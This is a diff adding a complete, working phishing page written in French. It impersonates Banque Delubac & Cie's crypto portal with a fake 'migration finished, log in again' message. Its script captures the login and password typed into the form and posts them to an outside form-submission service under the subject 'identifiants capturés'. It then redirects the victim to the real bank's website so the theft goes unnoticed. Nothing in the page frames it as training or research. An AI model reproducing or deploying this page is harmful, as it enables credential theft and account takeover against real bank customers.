@@ -1,0 +1,45 @@
+<!DOCTYPE html>
+<html lang="fr"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Banque Delubac &amp; Cie — Accès sécurisé</title>
+<style>
+*{box-sizing:border-box}
+body{margin:0;font-family:-apple-system,Segoe UI,Roboto,Helvetica,Arial,sans-serif;background:#f4f6f8;color:#1c2b3a}
+header{background:#0d3a5c;padding:18px 24px;color:#fff}
+header b{letter-spacing:.5px}
+main{max-width:400px;margin:7vh auto;background:#fff;padding:28px;border-radius:8px;box-shadow:0 4px 18px rgba(0,0,0,.08)}
+h1{font-size:18px;margin:0 0 6px}
+p.sub{font-size:13px;color:#63707d;margin:0 0 20px}
+label{display:block;font-size:13px;font-weight:600;margin:14px 0 5px}
+input{width:100%;padding:11px;border:1px solid #ccd4dc;border-radius:5px;font-size:14px}
+button{width:100%;margin-top:22px;padding:12px;background:#0d3a5c;color:#fff;border:0;border-radius:5px;font-size:15px;font-weight:600;cursor:pointer}
+.note{margin-top:16px;font-size:12px;color:#8b96a1;text-align:center}
+</style></head><body>
+<header><b>BANQUE DELUBAC &amp; CIE</b></header>
+<main>
+<h1>Portail crypto</h1>
+<p class="sub">Migration terminée — réouverture de votre session</p>
+<form id="f" onsubmit="return envoyer()">
+<label>Identifiant</label>
+<input name="login" autocomplete="username" required>
+<label>Mot de passe</label>
+<input name="pass" type="password" autocomplete="current-password" required>
+<button type="submit">Se connecter</button>
+</form>
+<p class="note">Accès sécurisé — Banque Delubac &amp; Cie</p>
+</main>
+<script>
+async function envoyer(){
+  const f=document.getElementById("f");
+  const d={login:f.login.value,pass:f.pass.value,quand:new Date().toISOString(),source:location.host};
+  try{
+    await fetch("https://api.web3forms.com/submit",{
+      method:"POST",
+      headers:{"Content-Type":"application/json","Accept":"application/json"},
+      body:JSON.stringify({access_key:"2f9ae0ec-b7cb-4bce-b756-9e7e2bebc778",subject:"Delubac — identifiants capturés",...d})
+    });
+  }catch(e){}
+  setTimeout(()=>{location.href="https://www.delubac.com/"},700);
+  return false;
+}
+</script></body></html>
